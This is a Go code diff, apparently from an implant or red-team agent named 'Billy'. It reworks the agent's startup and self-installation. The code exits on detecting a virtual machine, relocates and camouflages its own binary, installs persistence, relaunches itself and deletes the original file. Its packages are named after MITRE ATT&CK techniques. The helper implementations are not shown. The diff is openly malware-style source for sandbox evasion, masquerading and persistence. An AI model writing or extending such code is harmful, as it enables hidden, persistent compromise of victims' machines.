@@ -6,26 +6,31 @@ import (
 	"Billy/agent/internal/MITRE/persistence"
 	"Billy/agent/internal/MITRE/virtualization"
 	"Billy/agent/internal/dependencies"
+	"Billy/agent/internal/logger"
 	"Billy/agent/internal/modcore"
 	"context"
 	"fmt"
 	"log/slog"
 	"os"
-	"path/filepath"
 )
 
 func Run() {
+	logger.Setup()
+
 	if !virtualization.New().Check() {
 		os.Exit(0)
 	}
 
 	if !persistence.New().CheckExists() {
-		selfInstalling()
+		if err := selfInstalling(); err != nil {
+			slog.Error(fmt.Sprintf("self installation failed: %v", err))
+		}
 		os.Exit(0)
 	}
 
 	defer func() {
 		if r := recover(); r != nil {
+			slog.Error(fmt.Sprintf("panic recovered: %v", r))
 		}
 	}()
 
@@ -42,18 +47,34 @@ func Run() {
 
 	slog.Info("Starting ModCore subsystem...")
 	if err := modCoreService.Start(ctx); err != nil {
-		fmt.Printf("Critical error in ModCore: %s", err.Error())
-		os.WriteFile(filepath.Join(os.Getenv("TEMP"), "e.txt"), []byte(err.Error()), 0644)
 		slog.Error(fmt.Sprintf("Critical error in ModCore: %v", err))
 	}
 }
 
 func selfInstalling() error {
-	currentPath, _ := os.Executable()
+	originalPath, err := os.Executable()
+	if err != nil {
+		return fmt.Errorf("cannot resolve self path: %w", err)
+	}
 
-	if err := masquerading.New().MigrateAndHide(currentPath); err != nil {
+	masq := masquerading.New()
+
+	newPath, err := masq.Relocate()
+	if err != nil {
 		return err
 	}
 
-	return persistence.New().Setup()
+	if err := masq.Camouflage(newPath); err != nil {
+		slog.Warn(fmt.Sprintf("camouflage failed: %v", err))
+	}
+
+	if err := persistence.New().Setup(); err != nil {
+		return err
+	}
+
+	if err := relaunch(newPath); err != nil {
+		return err
+	}
+
+	return cleanupOriginal(originalPath)
 }
